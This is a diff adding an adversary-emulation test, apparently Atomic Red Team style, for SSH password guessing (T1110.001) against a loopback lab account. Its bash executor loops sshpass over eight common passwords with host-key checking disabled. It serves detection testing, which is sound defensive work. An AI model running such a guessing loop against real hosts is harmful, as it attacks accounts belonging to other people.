@@ -1,0 +1,14 @@
+attack_technique: T1110.001
+display_name: SSH password guessing (lab custom, loopback only)
+atomic_tests:
+- name: guess 8 common passwords over ssh
+  description: Tries eight common passwords against the lab account on the lab sshd. Every attempt fails.
+  supported_platforms: [linux]
+  executor:
+    name: bash
+    command: |
+      for p in password 123456 letmein admin qwerty toor changeme welcome1; do
+        sshpass -p "$p" ssh -p 2222 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null \
+          -o PubkeyAuthentication=no -o PreferredAuthentications=password -o NumberOfPasswordPrompts=1 labops@127.0.0.1 true 2>/dev/null
+      done
+      exit 0
